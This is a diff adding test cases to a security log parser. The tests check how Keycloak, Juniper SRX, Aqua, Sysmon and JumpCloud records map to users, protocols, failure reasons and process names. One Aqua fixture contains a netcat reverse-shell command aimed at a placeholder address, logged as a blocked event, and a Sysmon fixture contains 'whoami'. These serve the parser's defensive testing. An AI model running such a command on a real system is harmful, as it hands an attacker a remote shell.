@@ -4648,7 +4648,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 318;    // may only grow
+  const FIXED_FLOOR = 325;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -8804,6 +8804,110 @@ const covered = new Set<string>();
     ok(!re.test("GetSecretValue by arn:aws:iam::111:user/mallory service=secretsmanager.amazonaws.com resource=prod/db"),
       "3dc: AWS Secrets Manager is not Kubernetes");
   }
+}
+
+// ── 3dd. The wrong value in a typed column, and the reason nobody kept ──────
+//
+// Two sweeps. First: a typed column holding something that is not what the
+// column means — an address on the wrong end, a `user` that is not a user. That
+// is worse than an empty column, because it answers confidently and wrongly.
+// (No address inversions were found across the 3194 realistic records.) Second:
+// a vendor's own reason or error code reaching neither message nor fields.
+{
+  // Keycloak sends BOTH `userId=<uuid>` and `username=`, and the chain put the
+  // GUID first. The same person was `f47ac10b-58cc-…` on a record carrying a
+  // userId and `jsmith` on one that was not — so a brute-force rule grouped by
+  // user split one account's failures across two identities, and a search for
+  // the human name missed the events that named them.
+  const kc: any = parseLogLine(
+    "2024-01-15 10:29:00,123 WARN [org.keycloak.events] (default task-1) type=LOGIN_ERROR, "
+    + "realmId=master, clientId=account, userId=f47ac10b-58cc-4372-a567-0e02b2c3d479, "
+    + "ipAddress=10.60.70.80, error=invalid_user_credentials, username=jsmith");
+  ok(kc?.user === "jsmith",
+    `3dd: the name is the identity, not the GUID (got ${kc?.user})`);
+  ok(kc?.fields?.userId === "f47ac10b-58cc-4372-a567-0e02b2c3d479",
+    `3dd: …and the GUID is kept as a join key (got ${JSON.stringify(kc?.fields)})`);
+  // `(\S+)` swallowed the delimiter in the comma-delimited form, so every value
+  // carried a trailing comma: type "LOGIN_ERROR," realm "master,".
+  ok(/\bLOGIN_ERROR\b/.test(String(kc?.message)) && !/,/.test(String(kc?.message)),
+    `3dd: no delimiter is captured into a value (got ${kc?.message})`);
+  // `error=` is Keycloak's own reason, and it reached nothing. A wrong password
+  // and an already-tripped lockout call for different responses.
+  ok(/invalid_user_credentials/.test(String(kc?.message))
+     && kc?.fields?.failureReason === "invalid_user_credentials",
+    `3dd: Keycloak's own reason survives (got ${kc?.message})`);
+  // A record with no userId must not invent one, and must still name the user.
+  const kcNoId: any = parseLogLine(
+    "2026-07-21 08:57:41,880 WARN  [org.keycloak.events] (default task-12) type=LOGIN_ERROR "
+    + "realmId=corp clientId=vpn-portal userId=null ipAddress=198.51.100.23 "
+    + "error=invalid_user_credentials username=admin");
+  ok(kcNoId?.user === "admin" && kcNoId?.fields?.userId === undefined,
+    `3dd: userId=null is a sentinel, not an identity (got ${kcNoId?.user}/${JSON.stringify(kcNoId?.fields)})`);
+
+  // Juniper SRX security events spell the protocol `protocol-id`, as an IANA
+  // NUMBER. Only `protocol` was read, so the column was blank on every real
+  // record and the message rendered a doubled space where it belonged — the
+  // visible hole that led here. The policy that made the decision, the service
+  // it matched and the SRX's own reason were dropped with it.
+  const srx: any = parseLogLine(JSON.stringify({
+    "event-time": "2026-07-14T09:12:33.421Z", hostname: "srx-edge-01",
+    "event-tag": "RT_FLOW_SESSION_DENY", "source-address": "203.0.113.45",
+    "source-port": "51022", "destination-address": "10.4.20.15",
+    "destination-port": "445", "service-name": "junos-smb", "protocol-id": "6",
+    "policy-name": "deny-inbound-smb", "source-zone-name": "untrust",
+    "destination-zone-name": "trust", application: "UNKNOWN", username: "N/A",
+    reason: "policy deny" }));
+  ok(srx?.protocol === "tcp", `3dd: protocol-id 6 is TCP (got ${srx?.protocol})`);
+  ok(!/ {2,}/.test(String(srx?.message)),
+    `3dd: no gap where the protocol went missing (got ${JSON.stringify(srx?.message)})`);
+  ok(/policy=deny-inbound-smb/.test(String(srx?.message)) && /service=junos-smb/.test(String(srx?.message)),
+    `3dd: which policy denied it, and what it matched (got ${srx?.message})`);
+  ok(srx?.fields?.policyName === "deny-inbound-smb" && srx?.fields?.failureReason === "policy deny",
+    `3dd: …as columns too (got ${JSON.stringify(srx?.fields)})`);
+  // `username: "N/A"` is a literal, not a name — filing it would let a
+  // groupBy-user rule count unrelated flows as one principal.
+  ok(!srx?.user, `3dd: "N/A" is not a user (got ${srx?.user})`);
+
+  // `Image` is a process-name synonym for Sysmon, where it is a filesystem path
+  // to the executable. Container tooling spells a CONTAINER IMAGE the same way,
+  // and it is not a process: an Aqua runtime block whose actual process was `nc`
+  // filed processName="registry.acme.io/payments/api:1.24.3", and a containerd
+  // pull failure did the same. A search for processName=nc missed the record.
+  const aqua: any = parseLogLine(JSON.stringify({
+    id: 4471293, time: 1786110123, category: "runtime_policy", type: "Runtime Policy",
+    action: "Block", result: 1, user: "root", control: "Executables Blacklist",
+    rule: "block-netcat", reason: "Executable /usr/bin/nc is blacklisted",
+    policy_name: "prod-container-runtime", image: "registry.acme.io/payments/api:1.24.3",
+    container_name: "payments-api", host_name: "aqua-node-04.acmecorp.com",
+    process_name: "nc", cmd: "/usr/bin/nc -e /bin/sh 203.0.113.9 4444" }));
+  ok(aqua?.fields?.processName === undefined,
+    `3dd: a registry reference is not a process name (got ${aqua?.fields?.processName})`);
+  // …and the Sysmon meaning of `Image` must still work — this is a shared
+  // helper, and narrowing it must not cost Windows its process name.
+  const sysmon: any = parseLogLine(
+    "EventID=1 Microsoft-Windows-Sysmon/Operational Image=C:\\Windows\\System32\\cmd.exe "
+    + 'CommandLine="cmd.exe /c whoami" User=CORP\\jdoe Computer=WKS-01');
+  ok(sysmon?.fields?.processName === "C:\\Windows\\System32\\cmd.exe",
+    `3dd: a Sysmon Image is still a process name (got ${sysmon?.fields?.processName})`);
+
+  // JumpCloud sends its own summary in `message` and its reason in `error`, and
+  // both were discarded: a failed LDAP bind read "bind user=svc-app
+  // service=ldap result=failure", which does not say why.
+  const jc: any = parseLogLine(JSON.stringify({
+    id: "64def567890abcdef1234567", service: "ldap",
+    timestamp: "2026-06-30T23:00:00Z", event_type: "bind", success: false,
+    error: "invalid credentials", username: "svc-app", organization: "5f0abc123",
+    client_ip: "10.0.20.5", message: "LDAP bind failed" }));
+  ok(/invalid credentials/.test(String(jc?.message)),
+    `3dd: JumpCloud's own reason survives (got ${jc?.message})`);
+  ok(jc?.fields?.failureReason === "invalid credentials",
+    `3dd: …as a column (got ${JSON.stringify(jc?.fields)})`);
+  // A SUCCESSFUL bind carries no reason and must not gain one.
+  const jcOk: any = parseLogLine(JSON.stringify({
+    id: "64d", service: "ldap", timestamp: "2026-06-30T23:00:01Z",
+    event_type: "bind", success: true, username: "svc-app", client_ip: "10.0.20.5" }));
+  ok(!jcOk?.fields?.failureReason && jcOk?.level === "info",
+    `3dd: a successful bind invents no failure (got ${JSON.stringify(jcOk?.fields)})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
